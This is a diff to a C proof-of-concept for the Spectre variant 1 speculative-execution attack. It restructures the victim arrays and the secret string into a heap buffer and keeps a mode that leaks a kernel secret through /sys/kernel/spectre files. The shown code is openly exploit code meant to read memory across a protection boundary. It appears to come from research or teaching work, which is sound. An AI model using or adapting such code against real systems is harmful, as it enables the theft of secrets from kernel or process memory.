@@ -20,10 +20,24 @@
 /********************************************************************
 Victim code.
 ********************************************************************/
-unsigned int array1_size_static = 16;
-unsigned int *array1_size = &array1_size_static;
-uint8_t unused1[64];
-uint8_t array1_static[160] = {
+#define ARRAY1_SIZE_OFFSET 0
+#define ARRAY1_OFFSET 512
+#define OFFSET_OFFSET 1024
+#define ARRAY2_OFFSET 4096
+#define ARRAY2_CHAR_SIZE 512
+#define ARRAY2_SIZE (256 * ARRAY2_CHAR_SIZE)
+#define FILE_SIZE (ARRAY2_SIZE + ARRAY2_OFFSET)
+#define SECRET_OFFSET (ARRAY2_SIZE + ARRAY2_OFFSET + 4096)
+#define FILE_SIZE_USER (SECRET_OFFSET + 4096)
+
+static uint8_t *file_map;
+static uint32_t *array1_size;
+static unsigned long *offset;
+static uint8_t *array1;
+static uint8_t *array2;
+static char *secret;
+
+static const uint8_t array1_rom[160] = {
   1,
   2,
   3,
@@ -41,16 +55,9 @@ uint8_t array1_static[160] = {
   15,
   16
 };
-uint8_t *array1 = array1_static;
-unsigned long offset_static;
-unsigned long *offset = &offset_static;
-uint8_t unused2[64];
-#define ARRAY2_CHAR_SIZE 512
-#define ARRAY2_SIZE (256 * ARRAY2_CHAR_SIZE)
-uint8_t array2_static[ARRAY2_SIZE];
-uint8_t *array2 = array2_static;
 
-char * secret = "The Magic Words are Squeamish Ossifrage.";
+static const char secret_rom[] = "The Magic Words are Squeamish Ossifrage.";
+
 
 uint8_t temp = 0; /* Used so compiler won’t optimize out victim_function() */
 int leak_kernel = 0;
@@ -194,32 +201,20 @@ void readMemoryByte(size_t malicious_x, uint8_t value[2], int score[2]) {
   value[1] = (uint8_t) k;
   score[1] = results[k];
 }
-#define ARRAY1_SIZE_OFFSET 0
-#define ARRAY1_OFFSET 512
-#define OFFSET_OFFSET 1024
-#define ARRAY2_OFFSET 4096
-#define ARRAY2_CHAR_SIZE 512
-#define ARRAY2_SIZE (256 * ARRAY2_CHAR_SIZE)
-#define FILE_SIZE (ARRAY2_SIZE + ARRAY2_OFFSET)
-
 
 #define SPECTRE_SECRET_FILE "/sys/kernel/spectre/secret"
 #define SPECTRE_GADGET_FILE "/sys/kernel/spectre/gadget"
 int main(int argc,
   const char * * argv) {
-  unsigned long malicious_x = (unsigned long)(secret - (char * ) array1); /* default for malicious_x */
+  unsigned long malicious_x;
   int i, score[2], len = 40;
   uint8_t value[2];
   char secret_cheat[4096];
   uint8_t *addr_spectre;
-  /*unsigned long long addr;*/
   const char secret_to_guess[128];
 
-  if (argc == 3) {
-    sscanf(argv[1], "%p", (void * * )( & malicious_x));
-    malicious_x -= (unsigned long) array1; /* Convert input value into a pointer */
-    sscanf(argv[2], "%d", & len);
-  } else if (access(SPECTRE_SECRET_FILE, R_OK) != -1) {
+
+  if (access(SPECTRE_SECRET_FILE, R_OK) != -1) {
     leak_kernel = 1;
     f_secret = open(SPECTRE_SECRET_FILE, O_RDONLY);
     if (f_secret == -1) {
@@ -250,7 +245,26 @@ int main(int argc,
         perror("Error: ");
         return -1;
     }
+  } else {
+    file_map = malloc(FILE_SIZE_USER);
+    if (!file_map) {
+        printf("Error while requesting device memory\n");
+        return -1;
+    }
+    array1_size = (unsigned int *)&file_map[ARRAY1_SIZE_OFFSET];
+    array1 = &file_map[ARRAY1_OFFSET];
+    array2 = &file_map[ARRAY2_OFFSET];
+    offset = (unsigned long *)&file_map[OFFSET_OFFSET];
+    secret = &file_map[SECRET_OFFSET];
+    memcpy(secret, secret_rom, sizeof(secret_rom));
+
+    memcpy(array1, array1_rom, sizeof(array1_rom));
+    *array1_size = 16;
+
+    malicious_x = (unsigned long)(secret - (char * ) array1);
   }
+
+
   for (i = 0; i < ARRAY2_SIZE; i++)
     array2[i] = 'A'; /* write to array2 so in RAM not copy-on-write zero pages */
 
@@ -270,6 +284,8 @@ int main(int argc,
     close(f_secret);
     close(f_gadget);
     close(f_spectre);
+  } else {
+    free(file_map);
   }
   return (0);
 }
